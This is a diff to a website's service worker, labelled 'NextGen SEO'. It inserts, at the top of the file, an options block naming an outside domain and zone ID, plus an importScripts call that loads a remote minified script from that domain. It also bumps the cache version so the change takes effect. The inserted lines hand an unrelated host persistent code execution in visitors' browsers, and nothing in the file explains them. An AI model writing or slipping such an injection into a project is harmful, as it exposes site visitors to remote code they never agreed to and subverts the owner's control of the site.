@@ -1,3 +1,10 @@
+self.options = {
+  domain: '3nbf4.com',
+  zoneId: 12517512,
+};
+self.lary = '';
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw');
+
 /*
  * NextGen SEO — service worker
  *
@@ -11,7 +18,7 @@
  * downloaded again.
  */
 
-const VERSION = 'v4';
+const VERSION = 'v5';
 const SHELL_CACHE = `ngseo-shell-${VERSION}`;
 const ASSET_CACHE = `ngseo-assets-${VERSION}`;
 const MEDIA_CACHE = `ngseo-media-${VERSION}`;
